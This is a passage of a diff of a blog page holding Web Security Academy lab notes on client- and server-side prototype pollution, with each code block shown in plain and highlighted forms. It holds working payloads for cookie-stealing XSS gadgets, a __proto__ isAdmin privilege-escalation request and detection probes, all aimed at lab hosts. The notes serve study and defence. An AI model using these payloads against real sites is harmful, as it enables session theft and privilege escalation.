class="string">&quot;https://0a62000303cbd84f8051f313000400dd.web-security-academy.net/chat?constructor[prototype][hitCallback]=alert(document.cookie)&amp;constructor.prototype.hitCallback=alert(document.cookie)&amp;__proto__.hitCallback=alert(document.cookie)&amp;__proto__[hitCallback]=alert(document.cookie)&amp;constrconstructoructor[prototype][hitCallback]=alert(document.cookie)&amp;constrconstructoructor.prototype.hitCallback=alert(document.cookie)&amp;__pro__proto__to__.hitCallback=alert(document.cookie)&amp;__pro__proto__to__[hitCallback]=alert(document.cookie)#constructor[prototype][hitCallback]=alert(document.cookie)&amp;constructor.prototype.hitCallback=alert(document.cookie)&amp;__proto__.hitCallback=alert(document.cookie)&amp;__proto__[hitCallback]=alert(document.cookie)&amp;constrconstructoructor[prototype][hitCallback]=alert(document.cookie)&amp;constrconstructoructor.prototype.hitCallback=alert(document.cookie)&amp;__pro__proto__to__.hitCallback=alert(document.cookie)&amp;__pro__proto__to__[hitCallback]=alert(document.cookie)&quot;</span></span></span><br><span class="line"><span class="language-javascript"></span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">h1</span>&gt;</span>404 - Page not found<span class="tag">&lt;/<span class="name">h1</span>&gt;</span></span><br><span class="line">The URL you are requesting is no longer available</span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="prototype-pollution-browser-apis">Prototype Pollution Browser APIS</h3>
+<h3 id="prototype-pollution-browser-apis"><a href="#prototype-pollution-browser-apis" class="headerlink" title="prototype-pollution-browser-apis"></a>Prototype Pollution Browser APIS</h3>
 <hr>
 <ul>
 <li>Exploiting <code>fetch()</code>-: The Fetch API provides a simple way for developers to trigger HTTP requests using JavaScript. The fetch() method accepts two arguments:The URL to which you want to send the request.An options object that lets you to control parts of the request, such as the method, headers, body parameters, and so on.</li>
 <li>Making a normal <code>POST</code> request-:</li>
 </ul>
-<pre><code class="language-js">fetch('https://normal-website.com/my-account/change-email', {
-    method: 'POST',
-    body: 'user=carlos&amp;email=carlos%40ginandjuice.shop'
-})
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_">fetch</span>(<span class="string">&#x27;https://normal-website.com/my-account/change-email&#x27;</span>, &#123;</span><br><span class="line">    <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>,</span><br><span class="line">    <span class="attr">body</span>: <span class="string">&#x27;user=carlos&amp;email=carlos%40ginandjuice.shop&#x27;</span></span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>As you can see, we've explicitly defined method and body properties, but there are a number of other possible properties that we've left undefined. In this case, if an attacker can find a suitable source, they could potentially pollute Object.prototype with their own headers property. This may then be inherited by the options object passed into fetch() and subsequently used to generate the request.</li>
 <li>Vulnerable code-:</li>
 </ul>
-<pre><code class="language-js">fetch('/my-products.json',{method:&quot;GET&quot;})
-    .then((response) =&gt; response.json())
-    .then((data) =&gt; {
-        let username = data['x-username'];
-        let message = document.querySelector('.message');
-        if(username) {
-            message.innerHTML = `My products. Logged in as &lt;b&gt;${username}&lt;/b&gt;`;
-        }
-        let productList = document.querySelector('ul.products');
-        for(let product of data) {
-            let product = document.createElement('li');
-            product.append(product.name);
-            productList.append(product);
-        }
-    })
-    .catch(console.error);
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_">fetch</span>(<span class="string">&#x27;/my-products.json&#x27;</span>,&#123;<span class="attr">method</span>:<span class="string">&quot;GET&quot;</span>&#125;)</span><br><span class="line">    .<span class="title function_">then</span>(<span class="function">(<span class="params">response</span>) =&gt;</span> response.<span class="title function_">json</span>())</span><br><span class="line">    .<span class="title function_">then</span>(<span class="function">(<span class="params">data</span>) =&gt;</span> &#123;</span><br><span class="line">        <span class="keyword">let</span> username = data[<span class="string">&#x27;x-username&#x27;</span>];</span><br><span class="line">        <span class="keyword">let</span> message = <span class="variable language_">document</span>.<span class="title function_">querySelector</span>(<span class="string">&#x27;.message&#x27;</span>);</span><br><span class="line">        <span class="keyword">if</span>(username) &#123;</span><br><span class="line">            message.<span class="property">innerHTML</span> = <span class="string">`My products. Logged in as &lt;b&gt;<span class="subst">$&#123;username&#125;</span>&lt;/b&gt;`</span>;</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">let</span> productList = <span class="variable language_">document</span>.<span class="title function_">querySelector</span>(<span class="string">&#x27;ul.products&#x27;</span>);</span><br><span class="line">        <span class="keyword">for</span>(<span class="keyword">let</span> product <span class="keyword">of</span> data) &#123;</span><br><span class="line">            <span class="keyword">let</span> product = <span class="variable language_">document</span>.<span class="title function_">createElement</span>(<span class="string">&#x27;li&#x27;</span>);</span><br><span class="line">            product.<span class="title function_">append</span>(product.<span class="property">name</span>);</span><br><span class="line">            productList.<span class="title function_">append</span>(product);</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;)</span><br><span class="line">    .<span class="title function_">catch</span>(<span class="variable language_">console</span>.<span class="property">error</span>);</span><br></pre></td></tr></table></figure>
 <ul>
 <li>To exploit this, an attacker could pollute Object.prototype with a headers property containing a malicious x-username header as follows:</li>
 </ul>
-<pre><code>?__proto__[headers][x-username]=&lt;img/src/onerror=alert(1)&gt;
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">?__proto__[headers][x-username]=&lt;img/src/onerror=alert(1)&gt;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Prototype pollution via <code>Object.defineProperty()</code></li>
 <li>Developers with some knowledge of prototype pollution may attempt to block potential gadgets by using the Object.defineProperty() method. This enables you to set a non-configurable, non-writable property directly on the affected object as follows:</li>
 </ul>
-<pre><code class="language-js">Object.defineProperty(vulnerableObject, 'gadgetProperty', {
-    configurable: false,
-    writable: false
-})
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="title class_">Object</span>.<span class="title function_">defineProperty</span>(vulnerableObject, <span class="string">&#x27;gadgetProperty&#x27;</span>, &#123;</span><br><span class="line">    <span class="attr">configurable</span>: <span class="literal">false</span>,</span><br><span class="line">    <span class="attr">writable</span>: <span class="literal">false</span></span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>
 <p>This may initially seem like a reasonable mitigation attempt as this prevents the vulnerable object from inheriting a malicious version of the gadget property via the prototype chain. However, this approach is inherently flawed.Just like the fetch() method we looked at earlier, Object.defineProperty() accepts an options object, known as a &quot;descriptor&quot;. You can see this in the example above. Among other things, developers can use this descriptor object to set an initial value for the property that's being defined. However, if the only reason that they're defining this property is to protect against prototype pollution, they might not bother setting a value at all.In this case, an attacker may be able to bypass this defense by polluting Object.prototype with a malicious value property. If this is inherited by the descriptor object passed to Object.defineProperty(), the attacker-controlled value may be assigned to the gadget property after all.</p>
@@ -634,15 +314,13 @@ The URL you are requesting is no longer available
 <p>Solving the challenge-:Url</p>
 </li>
 </ul>
-<pre><code>https://0a0800be0322ce61805912f8004f00fe.web-security-academy.net/?__proto__[value]=data:,alert(1);//
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://0a0800be0322ce61805912f8004f00fe.web-security-academy.net/?__proto__[value]=data:,alert(1);//</span><br></pre></td></tr></table></figure>
 <ul>
 <li>I checked <a target="_blank" rel="noopener" href="https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/Object/defineProperty">mozilla</a> for how <code>Object.defineProperty()</code> works.It takes in argument <code>descriptor</code> which is an object requiring values passed into keys <code>value</code>,<code>configurable</code> and <code>writable</code>.<code>Value</code> allows us to set the defined value of an object's property.If not set, it can lead to prototype pollution and allow an attacker set <code>value</code> at <code>Object.prototype</code>.Gadget-:</li>
 </ul>
-<pre><code class="language-js">Object.defineProperty(config, 'transport_url', {configurable: false, writable: false}); //value key is not set
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="title class_">Object</span>.<span class="title function_">defineProperty</span>(config, <span class="string">&#x27;transport_url&#x27;</span>, &#123;<span class="attr">configurable</span>: <span class="literal">false</span>, <span class="attr">writable</span>: <span class="literal">false</span>&#125;); <span class="comment">//value key is not set</span></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="server-side-prototype-pollution">Server-side Prototype Pollution</h3>
+<h3 id="server-side-prototype-pollution"><a href="#server-side-prototype-pollution" class="headerlink" title="server-side-prototype-pollution"></a>Server-side Prototype Pollution</h3>
 <hr>
 <ul>
 <li>
@@ -651,90 +329,39 @@ The URL you are requesting is no longer available
 <li>
 <p>An easy trap for developers to fall into is forgetting or overlooking the fact that a JavaScript for...in loop iterates over all of an object's enumerable properties, including ones that it has inherited via the prototype chain.E.g</p>
 </li>
-</ul>
-<img width="1072" height="456" alt="image" src="https://github.com/user-attachments/assets/5b2064f4-e867-4234-812c-ac3c27ba4b48" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/5b2064f4-e867-4234-812c-ac3c27ba4b48'><img width="1072" height="456" alt="image" src="https://github.com/user-attachments/assets/5b2064f4-e867-4234-812c-ac3c27ba4b48" />
 <ul>
 <li>This also applies to arrays, where a for...in loop first iterates over each index, which is essentially just a numeric property key under the hood, before moving on to any inherited properties as well.</li>
-</ul>
-<img width="1049" height="356" alt="image" src="https://github.com/user-attachments/assets/debf59e1-cb7b-4ff9-a65d-b6a301e8edb5" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/debf59e1-cb7b-4ff9-a65d-b6a301e8edb5'><img width="1049" height="356" alt="image" src="https://github.com/user-attachments/assets/debf59e1-cb7b-4ff9-a65d-b6a301e8edb5" />
 <ul>
 <li>Lab-: Privilege Escalation with Server-Side pollution-:</li>
 <li>Solution-:</li>
 </ul>
-<pre><code class="language-http">POST /my-account/change-address HTTP/2
-Host: 0a80008a04aab2458188702000950037.web-security-academy.net
-Cookie: session=RpBd2708AlwcHGnQTiusLdpPJW5z02B1
-Content-Length: 168
-Sec-Ch-Ua-Platform: &quot;Linux&quot;
-User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36
-Sec-Ch-Ua: &quot;Chromium&quot;;v=&quot;140&quot;, &quot;Not=A?Brand&quot;;v=&quot;24&quot;, &quot;Brave&quot;;v=&quot;140&quot;
-Content-Type: application/json;charset=UTF-8
-Sec-Ch-Ua-Mobile: ?0
-Accept: */*
-Sec-Gpc: 1
-Accept-Language: en-US,en;q=0.8
-Origin: https://0a80008a04aab2458188702000950037.web-security-academy.net
-Sec-Fetch-Site: same-origin
-Sec-Fetch-Mode: cors
-Sec-Fetch-Dest: empty
-Referer: https://0a80008a04aab2458188702000950037.web-security-academy.net/my-account
-Accept-Encoding: gzip, deflate, br
-Priority: u=1, i
-
-{&quot;address_line_1&quot;:&quot;Wiener HQ&quot;,&quot;address_line_2&quot;:&quot;One Wiener Way&quot;,&quot;city&quot;:&quot;Wienerville&quot;,&quot;postcode&quot;:&quot;BU1 1RP&quot;,&quot;country&quot;:&quot;UK&quot;,&quot;sessionId&quot;:&quot;RpBd2708AlwcHGnQTiusLdpPJW5z02B1&quot;,&quot;__proto__&quot;:{&quot;isAdmin&quot;:true}}
-</code></pre>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/my-account/change-address</span> <span class="meta">HTTP/2</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>0a80008a04aab2458188702000950037.web-security-academy.net</span><br><span class="line"><span class="attribute">Cookie</span><span class="punctuation">: </span>session=RpBd2708AlwcHGnQTiusLdpPJW5z02B1</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>168</span><br><span class="line"><span class="attribute">Sec-Ch-Ua-Platform</span><span class="punctuation">: </span>&quot;Linux&quot;</span><br><span class="line"><span class="attribute">User-Agent</span><span class="punctuation">: </span>Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36</span><br><span class="line"><span class="attribute">Sec-Ch-Ua</span><span class="punctuation">: </span>&quot;Chromium&quot;;v=&quot;140&quot;, &quot;Not=A?Brand&quot;;v=&quot;24&quot;, &quot;Brave&quot;;v=&quot;140&quot;</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json;charset=UTF-8</span><br><span class="line"><span class="attribute">Sec-Ch-Ua-Mobile</span><span class="punctuation">: </span>?0</span><br><span class="line"><span class="attribute">Accept</span><span class="punctuation">: </span>*/*</span><br><span class="line"><span class="attribute">Sec-Gpc</span><span class="punctuation">: </span>1</span><br><span class="line"><span class="attribute">Accept-Language</span><span class="punctuation">: </span>en-US,en;q=0.8</span><br><span class="line"><span class="attribute">Origin</span><span class="punctuation">: </span>https://0a80008a04aab2458188702000950037.web-security-academy.net</span><br><span class="line"><span class="attribute">Sec-Fetch-Site</span><span class="punctuation">: </span>same-origin</span><br><span class="line"><span class="attribute">Sec-Fetch-Mode</span><span class="punctuation">: </span>cors</span><br><span class="line"><span class="attribute">Sec-Fetch-Dest</span><span class="punctuation">: </span>empty</span><br><span class="line"><span class="attribute">Referer</span><span class="punctuation">: </span>https://0a80008a04aab2458188702000950037.web-security-academy.net/my-account</span><br><span class="line"><span class="attribute">Accept-Encoding</span><span class="punctuation">: </span>gzip, deflate, br</span><br><span class="line"><span class="attribute">Priority</span><span class="punctuation">: </span>u=1, i</span><br><span class="line"></span><br><span class="line"><span class="language-json"><span class="punctuation">&#123;</span><span class="attr">&quot;address_line_1&quot;</span><span class="punctuation">:</span><span class="string">&quot;Wiener HQ&quot;</span><span class="punctuation">,</span><span class="attr">&quot;address_line_2&quot;</span><span class="punctuation">:</span><span class="string">&quot;One Wiener Way&quot;</span><span class="punctuation">,</span><span class="attr">&quot;city&quot;</span><span class="punctuation">:</span><span class="string">&quot;Wienerville&quot;</span><span class="punctuation">,</span><span class="attr">&quot;postcode&quot;</span><span class="punctuation">:</span><span class="string">&quot;BU1 1RP&quot;</span><span class="punctuation">,</span><span class="attr">&quot;country&quot;</span><span class="punctuation">:</span><span class="string">&quot;UK&quot;</span><span class="punctuation">,</span><span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span><span class="string">&quot;RpBd2708AlwcHGnQTiusLdpPJW5z02B1&quot;</span><span class="punctuation">,</span><span class="attr">&quot;__proto__&quot;</span><span class="punctuation">:</span><span class="punctuation">&#123;</span><span class="attr">&quot;isAdmin&quot;</span><span class="punctuation">:</span><span class="literal"><span class="keyword">true</span></span><span class="punctuation">&#125;</span><span class="punctuation">&#125;</span></span></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="detecting-server-side-prototype-pollution-without-polluted-property-reflection">Detecting server-side prototype pollution without polluted property reflection</h3>
+<h3 id="detecting-server-side-prototype-pollution-without-polluted-property-reflection"><a href="#detecting-server-side-prototype-pollution-without-polluted-property-reflection" class="headerlink" title="detecting-server-side-prototype-pollution-without-polluted-property-reflection"></a>Detecting server-side prototype pollution without polluted property reflection</h3>
 <hr>
 <ul>
 <li>Installing Iconv for utf-7 encoding-:</li>
 </ul>
-<pre><code class="language-zsh">wget http://ftp.gnu.org/pub/gnu/libiconv/libiconv-1.11.tar.gz
-tar -xvf libiconv-1.11.tar.gz
-cd libiconv-1.11
-./configure --prefix=/usr/local/iconv
-</code></pre>
-<img width="1901" height="154" alt="image" src="https://github.com/user-attachments/assets/a5430512-7648-473d-af58-f857477efafa" />
+<figure class="highlight zsh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">wget http://ftp.gnu.org/pub/gnu/libiconv/libiconv-1.11.tar.gz</span><br><span class="line">tar <span class="attr">-xvf</span> libiconv-1.11.tar.gz</span><br><span class="line"><span class="built_in">cd</span> libiconv-1.11</span><br><span class="line">./configure <span class="attr">--prefix</span>=/usr/local/iconv</span><br></pre></td></tr></table></figure class='item-img' data-src='https://github.com/user-attachments/assets/a5430512-7648-473d-af58-f857477efafa'><img width="1901" height="154" alt="image" src="https://github.com/user-attachments/assets/a5430512-7648-473d-af58-f857477efafa" />
 <ul>
 <li>Most times the result of a prototype pollution attack doesn't get reflected due to the fact that it is not client side.One approach is to try injecting properties that match potential configuration options for the server. You can then compare the server's behavior before and after the injection to see whether this configuration change appears to have taken effect. If so, this is a strong indication that you've successfully found a server-side prototype pollution vulnerability.</li>
 <li>Techniques-:</li>
 </ul>
-<pre><code>Status code override
-JSON spaces override
-Charset override
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Status code override</span><br><span class="line">JSON spaces override</span><br><span class="line">Charset override</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Status code override-: Server-side JavaScript frameworks like Express allow developers to set custom HTTP response statuses. In the case of errors, a JavaScript server may issue a generic HTTP response, but include an error object in JSON format in the body. This is one way of providing additional details about why an error occurred, which may not be obvious from the default HTTP status.Although it's somewhat misleading, it's even fairly common to receive a 200 OK response, only for the response body to contain an error object with a different status.</li>
 </ul>
-<pre><code class="language-json">{
-    &quot;error&quot;: {
-        &quot;success&quot;: false,
-        &quot;status&quot;: 401,
-        &quot;message&quot;: &quot;You do not have permission to access this resource.&quot;
-    }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;error&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">        <span class="attr">&quot;success&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">false</span></span><span class="punctuation">,</span></span><br><span class="line">        <span class="attr">&quot;status&quot;</span><span class="punctuation">:</span> <span class="number">401</span><span class="punctuation">,</span></span><br><span class="line">        <span class="attr">&quot;message&quot;</span><span class="punctuation">:</span> <span class="string">&quot;You do not have permission to access this resource.&quot;</span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Node's http-errors module contains the following function for generating this kind of error response:</li>
 </ul>
-<pre><code class="language-js">function createError () {
-    //...
-    if (type === 'object' &amp;&amp; arg instanceof Error) {
-        err = arg
-        status = err.status || err.statusCode || status
-    } else if (type === 'number' &amp;&amp; i === 0) {
-    //...
-    if (typeof status !== 'number' ||
-    (!statuses.message[status] &amp;&amp; (status &lt; 400 || status &gt;= 600))) {
-        status = 500
-    }
-    //...
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">function</span> <span class="title function_">createError</span> (<span class="params"></span>) &#123;</span><br><span class="line">    <span class="comment">//...</span></span><br><span class="line">    <span class="keyword">if</span> (type === <span class="string">&#x27;object&#x27;</span> &amp;&amp; arg <span class="keyword">instanceof</span> <span class="title class_">Error</span>) &#123;</span><br><span class="line">        err = arg</span><br><span class="line">        status = err.<span class="property">status</span> || err.<span class="property">statusCode</span> || status</span><br><span class="line">    &#125; <span class="keyword">else</span> <span class="keyword">if</span> (type === <span class="string">&#x27;number&#x27;</span> &amp;&amp; i === <span class="number">0</span>) &#123;</span><br><span class="line">    <span class="comment">//...</span></span><br><span class="line">    <span class="keyword">if</span> (<span class="keyword">typeof</span> status !== <span class="string">&#x27;number&#x27;</span> ||</span><br><span class="line">    (!statuses.<span class="property">message</span>[status] &amp;&amp; (status &lt; <span class="number">400</span> || status &gt;= <span class="number">600</span>))) &#123;</span><br><span class="line">        status = <span class="number">500</span></span><br><span class="line">    &#125;</span><br><span class="line">    <span class="comment">//...</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>The line below tries to read <code>status</code> and <code>statusCode</code> from object <code>err</code> and if it is not explicitly stated by the developer.The properties can be polluted.Try polluting the prototype with your own status property. Be sure to use an obscure status code that is unlikely to be issued for any other reason.</li>
 </ul>
-<pre><code class="language-js"> status = err.status || err.statusCode || status
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">status = err.<span class="property">status</span> || err.<span class="property">statusCode</span> || status</span><br></pre></td></tr></table></figure>
 <ul>
 <li>
 <p>JSON Spaces Override-: he Express framework provides a <code>json spaces</code> option, which enables you to configure the number of spaces used to indent any JSON data in the response. In many cases, developers leave this property undefined as they're happy with the default value, making it susceptible to pollution via the prototype chain.If you've got access to any kind of JSON response, you can try polluting the prototype with your own json <code>spaces</code> property, then reissue the relevant request to see if the indentation in the JSON increases accordingly. You can perform the same steps to remove the indentation in order to confirm the vulnerability.This is an especially useful technique because it doesn't rely on a specific property being reflected. It's also extremely safe as you're effectively able to turn the pollution on and off simply by resetting the property to the same value as the default.Although the prototype pollution has been fixed in Express 4.17.4, websites that haven't upgraded may still be vulnerable.</p>
@@ -746,159 +373,64 @@ Charset override
 <p>Charset override-: Middleware like <code>body-parser</code> that preprocess request sbefore they're passed to the appropriate handler function. For example, the body-parser module is commonly used to parse the body of incoming requests in order to generate a req.body object. This contains another gadget that you can use to probe for server-side prototype pollution.Notice that the following code passes an options object into the read() function, which is used to read in the request body for parsing. One of these options, encoding, determines which character encoding to use. This is either derived from the request itself via the getCharset(req) function call, or it defaults to UTF-8.</p>
 </li>
 </ul>
-<pre><code class="language-js">var charset = getCharset(req) or 'utf-8'
-
-function getCharset (req) {
-    try {
-        return (contentType.parse(req).parameters.charset || '').toLowerCase()
-    } catch (e) {
-        return undefined
-    }
-}
-
-read(req, res, next, parse, debug, {
-    encoding: charset,
-    inflate: inflate,
-    limit: limit,
-    verify: verify
-})
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">var</span> charset = <span class="title function_">getCharset</span>(req) or <span class="string">&#x27;utf-8&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">function</span> <span class="title function_">getCharset</span> (<span class="params">req</span>) &#123;</span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> (contentType.<span class="title function_">parse</span>(req).<span class="property">parameters</span>.<span class="property">charset</span> || <span class="string">&#x27;&#x27;</span>).<span class="title function_">toLowerCase</span>()</span><br><span class="line">    &#125; <span class="keyword">catch</span> (e) &#123;</span><br><span class="line">        <span class="keyword">return</span> <span class="literal">undefined</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="title function_">read</span>(req, res, next, parse, debug, &#123;</span><br><span class="line">    <span class="attr">encoding</span>: charset,</span><br><span class="line">    <span class="attr">inflate</span>: inflate,</span><br><span class="line">    <span class="attr">limit</span>: limit,</span><br><span class="line">    <span class="attr">verify</span>: verify</span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Polluting the <code>charset</code> attribute will be possible through <code>content-type</code> properties</li>
 </ul>
-<pre><code class="language-json">{
-    &quot;sessionId&quot;:&quot;0123456789&quot;,
-    &quot;username&quot;:&quot;wiener&quot;,
-    &quot;role&quot;:&quot;default&quot;,
-    &quot;__proto__&quot;:{
-        &quot;content-type&quot;: &quot;application/json; charset=utf-7&quot;
-    }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span><span class="string">&quot;0123456789&quot;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;username&quot;</span><span class="punctuation">:</span><span class="string">&quot;wiener&quot;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;role&quot;</span><span class="punctuation">:</span><span class="string">&quot;default&quot;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;__proto__&quot;</span><span class="punctuation">:</span><span class="punctuation">&#123;</span></span><br><span class="line">        <span class="attr">&quot;content-type&quot;</span><span class="punctuation">:</span> <span class="string">&quot;application/json; charset=utf-7&quot;</span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Due to a bug in Node's _http_incoming module, this works even when the request's actual Content-Type header includes its own charset attribute. To avoid overwriting properties when a request contains duplicate headers, the _addHeaderLine() function checks that no property already exists with the same key before transferring properties to an IncomingMessage object</li>
 </ul>
-<pre><code class="language-js">IncomingMessage.prototype._addHeaderLine = _addHeaderLine;
-function _addHeaderLine(field, value, dest) {
-    // ...
-    } else if (dest[field] === undefined) {
-        // Drop duplicates
-        dest[field] = value;
-    }
-}
-</code></pre>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="title class_">IncomingMessage</span>.<span class="property"><span class="keyword">prototype</span></span>.<span class="property">_addHeaderLine</span> = _addHeaderLine;</span><br><span class="line"><span class="keyword">function</span> <span class="title function_">_addHeaderLine</span>(<span class="params">field, value, dest</span>) &#123;</span><br><span class="line">    <span class="comment">// ...</span></span><br><span class="line">    &#125; <span class="keyword">else</span> <span class="keyword">if</span> (dest[field] === <span class="literal">undefined</span>) &#123;</span><br><span class="line">        <span class="comment">// Drop duplicates</span></span><br><span class="line">        dest[field] = value;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 <p>If it does, the header being processed is effectively dropped. Due to the way this is implemented, this check (presumably unintentionally) includes properties inherited via the prototype chain. This means that if we pollute the prototype with our own content-type property, the property representing the real Content-Type header from the request is dropped at this point, along with the intended value derived from the header.</p>
 <ul>
 <li>Lab-: Detecting server-side prototype pollution without polluted property reflection</li>
 <li>Solution by tweaking <code>json spaces</code>-:</li>
 </ul>
-<pre><code class="language-json">{
-  &quot;address_line_1&quot;: &quot;Wiener HQ&quot;,
-  &quot;address_line_2&quot;: &quot;One Wiener Way&quot;,
-  &quot;city&quot;: &quot;Wienerville&quot;,
-  &quot;postcode&quot;: &quot;BU1 1RP&quot;,
-  &quot;country&quot;: &quot;UK&quot;,
-  &quot;sessionId&quot;: &quot;in1gBgf219ibnRiQgX2TWBVjrK808olK&quot;,
-  &quot;__proto__&quot;: {
-    &quot;json spaces&quot;: 3
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;address_line_1&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wiener HQ&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;address_line_2&quot;</span><span class="punctuation">:</span> <span class="string">&quot;One Wiener Way&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;city&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wienerville&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;postcode&quot;</span><span 